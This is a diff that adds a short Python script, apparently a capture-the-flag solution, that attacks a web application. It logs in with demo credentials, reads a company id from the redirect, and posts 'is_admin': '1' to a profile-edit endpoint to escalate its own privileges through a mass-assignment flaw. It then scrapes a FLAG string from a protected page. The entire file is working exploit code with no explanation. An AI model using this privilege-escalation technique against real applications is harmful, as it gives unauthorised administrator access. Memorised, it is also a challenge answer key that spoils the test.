@@ -1,0 +1,11 @@
+import sys, re, urllib.request, urllib.parse, http.cookiejar
+base = sys.argv[1].rstrip('/')
+cj = http.cookiejar.CookieJar()
+op = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
+r = op.open(base + '/token', urllib.parse.urlencode({'username': 'demo', 'password': 'demo'}).encode())
+cid = re.search(r'/company/(\d+)/jobs', r.geturl()).group(1)
+op.open(base + f'/edit_profile/{cid}', urllib.parse.urlencode({'name': 'demo', 'is_admin': '1'}).encode()).read()
+body = op.open(base + f'/company/{cid}/jobs').read().decode()
+m = re.search(r'FLAG\{[^}]+\}', body)
+if not m: sys.exit('no flag')
+print(m.group(0))
